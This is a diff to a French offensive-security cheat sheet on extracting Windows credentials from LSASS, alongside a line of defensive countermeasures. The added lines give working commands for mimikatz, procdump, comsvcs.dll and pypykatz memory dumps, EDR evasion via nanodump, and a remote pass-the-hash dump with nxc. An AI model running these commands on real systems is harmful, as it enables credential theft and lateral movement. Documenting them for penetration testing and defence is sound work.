@@ -35,6 +35,7 @@ sections:
       - "**Parade** : LSASS en PPL (RunAsPPL), Credential Guard, WDigest désactivé, admins locaux restreints (LAPS)."
   - titre: Outils
     points:
-      - "mimikatz `sekurlsa::logonpasswords`"
-      - "`procdump -ma lsass.exe lsass.dmp` puis `pypykatz lsa minidump lsass.dmp`"
-      - "`rundll32 comsvcs.dll, MiniDump <pid> dump.dmp full`"
+
+      - "mimikatz `sekurlsa::logonpasswords` — en SYSTEM (`token::elevate` sinon) ; `sekurlsa::ekeys` pour les clés Kerberos, `sekurlsa::dpapi` pour les maîtres, `lsadump::secrets` pour les secrets LSA."
+      - "`procdump -accepteula -ma lsass.exe lsass.dmp` puis `pypykatz lsa minidump lsass.dmp` — le dump se fait sur un autre poste ; `nanodump` (syscalls directs) contre les EDR."
+      - "`rundll32 comsvcs.dll, MiniDump <pid> lsass.dmp full` — en SYSTEM ; à distance, `nxc smb 10.0.0.20 -u administrateur -H <hash> --lsa` (LSA et SAM seulement)."
